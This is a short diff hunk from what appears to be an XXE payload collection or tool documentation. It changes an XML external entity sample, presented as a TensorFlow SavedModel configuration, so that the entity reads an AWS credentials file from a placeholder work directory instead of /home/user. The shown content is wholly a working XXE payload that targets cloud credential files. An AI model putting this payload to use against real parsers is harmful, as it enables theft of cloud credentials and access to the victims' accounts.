@@ -598,7 +598,7 @@ excel-xxe-gen --template template.xlsx \
 <!-- TensorFlow SavedModel配置XXE -->
 <?xml version="1.0"?>
 <!DOCTYPE foo [
-  <!ENTITY xxe SYSTEM "file:///home/user/.aws/credentials">
+  <!ENTITY xxe SYSTEM "file://<WORKDIR>/.aws/credentials">
 ]>
 <saved_model>
   <signature_def>&xxe;</signature_def>
